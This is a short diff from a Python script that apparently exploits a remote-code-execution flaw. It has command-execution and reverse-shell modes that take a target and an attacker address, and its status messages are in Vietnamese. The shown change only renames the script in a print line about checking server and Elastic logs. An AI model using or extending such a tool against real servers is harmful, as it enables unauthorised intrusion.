@@ -160,7 +160,7 @@ def mode_cmd(target, cmd, timeout=10):
     do_post(target, prefix, timeout)
     print()
     print("[*] Xem log trên server (SSH): journalctl -u cve-rsc --since '1 min ago'", flush=True)
-    print("[*] Xem trong Elastic: python rce.py --es --kw '__EXEC_CMD__'", flush=True)
+    print("[*] Xem trong Elastic: python react2shell.py --es --kw '__EXEC_CMD__'", flush=True)
 
 
 def mode_shell(target, attacker_addr, timeout=15, shell_binary="/bin/bash"):
